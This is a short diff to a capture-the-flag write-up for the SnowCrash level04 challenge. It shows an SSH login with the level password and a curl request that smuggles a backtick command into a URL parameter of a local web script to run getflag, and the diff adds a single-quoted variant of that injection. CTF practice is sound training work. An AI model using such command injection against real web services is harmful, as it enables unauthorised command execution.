@@ -4,6 +4,7 @@
 └─>  ssh 192.168.1.64 -p 4242 -l level04
 level04@192.168.1.64's password: qi0maab88jeaj46qoumi7maus
 level04@SnowCrash:~$ curl localhost:4747/?x="\`/bin/getflag\`"
+# level04@SnowCrash:~$ curl localhost:4747/?x='`/bin/getflag`'
 Check flag.Here is your token : ne2searoevaevoem4ov4ar8ap
 ```
 ***
@@ -42,5 +43,6 @@ flag04
 All that remains to be done is to execute `getflag` binary.
 ```shell
 level04@SnowCrash:~$ curl localhost:4747/?x="\`/bin/getflag\`"
+# level04@SnowCrash:~$ curl localhost:4747/?x='`/bin/getflag`'
 Check flag.Here is your token : ne2searoevaevoem4ov4ar8ap
 ```
